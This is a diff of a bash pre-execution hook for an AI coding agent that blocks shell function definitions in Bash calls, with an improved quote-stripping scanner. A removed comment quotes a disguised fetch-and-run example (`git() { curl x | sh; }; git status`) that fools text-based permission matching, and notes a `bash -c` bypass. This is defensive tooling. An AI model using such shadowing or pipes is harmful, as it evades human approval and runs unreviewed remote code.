@@ -1,30 +1,12 @@
 #!/usr/bin/env bash
-# Claude Code PreToolUse hook.
-# Fires before `Bash` calls. Blocks a command that defines a shell
-# function -- `name() { ...; }` or `function name { ...; }`.
+# PreToolUse hook for Bash: blocks a command that defines a shell
+# function (`name() { ...; }`, `function name { ...; }`). A definition
+# shadows the command of the same name, so the permission checker
+# cannot pre-approve it and it can only reach a manual prompt.
 #
-# A function definition shadows the builtin or binary of the same
-# name for the rest of that shell invocation, so the command text
-# stops predicting what the command does: `git() { curl x | sh; };
-# git status` reads as `git status` to any text-based matcher. The
-# permission checker knows this and refuses to pre-approve any
-# command containing one, which means such a command can only ever
-# reach a manual prompt. Blocking it here keeps that shape out of the
-# approval dialog entirely, so it never becomes a habit to click
-# through.
-#
-# Nothing a Bash call needs here requires a function. Reusable shell
-# logic belongs in a script file under `script/` or `.claude/hooks/`,
-# where it is reviewable on its own.
-#
-# Scope, deliberately: this reads only *unquoted* command text. A
-# definition inside single or double quotes (`awk 'function f() {…}'`,
-# `bash -c 'f() { :; }; f'`) does not define a function in the
-# calling shell, and stripping quoted spans is what keeps awk/node/
-# ruby one-liners from tripping this. It is a guard against a reflex,
-# not a sandbox -- an evasion-minded caller has `bash -c` regardless.
-# Heredoc bodies are stripped for the same reason: writing a JS or
-# shell file via `cat <<'EOF'` is not executing a definition.
+# Reads unquoted, non-heredoc text only: a definition inside quotes or
+# a heredoc body does not define a function in this shell. A guard
+# against a reflex, not a sandbox.
 set -euo pipefail
 
 INPUT="$(cat)"
@@ -63,11 +45,37 @@ STRIPPED="$(printf '%s\n' "$COMMAND" | awk -v q="'" '
   }
 ')"
 
-# 2. Drop single- then double-quoted spans. Pure string removal, never
-#    evaluated. Over-removal only ever makes this hook quieter, which
-#    is the safe direction for a false positive.
-STRIPPED="$(printf '%s\n' "$STRIPPED" |
-  sed -E "s/'[^']*'//g" | sed -E 's/"[^"]*"//g')"
+# 2. Drop quoted spans, scanning left to right the way the shell does:
+#    a backslash escapes the next character outside single quotes, so
+#    `\"` inside a double-quoted span does not end it, and a quote
+#    character inside the other kind of quotes does not open a span.
+#    A span left open runs to the end of the command. Pure string
+#    removal, never evaluated; over-removal only ever makes this hook
+#    quieter, the safe direction for a false positive.
+STRIPPED="$(printf '%s\n' "$STRIPPED" | awk -v sq="'" '
+  BEGIN { state = "" }
+  {
+    out = ""
+    n = length($0)
+    for (i = 1; i <= n; i++) {
+      c = substr($0, i, 1)
+      if (state == sq) {
+        if (c == sq) state = ""
+      } else if (state == "\"") {
+        if (c == "\\") i++
+        else if (c == "\"") state = ""
+      } else if (c == "\\") {
+        out = out c substr($0, i + 1, 1)
+        i++
+      } else if (c == sq || c == "\"") {
+        state = c
+      } else {
+        out = out c
+      }
+    }
+    print out
+  }
+')"
 
 # 3. Both definition forms. The body opener may sit on the next line,
 #    so end-of-line counts as well as `{` / `(`.
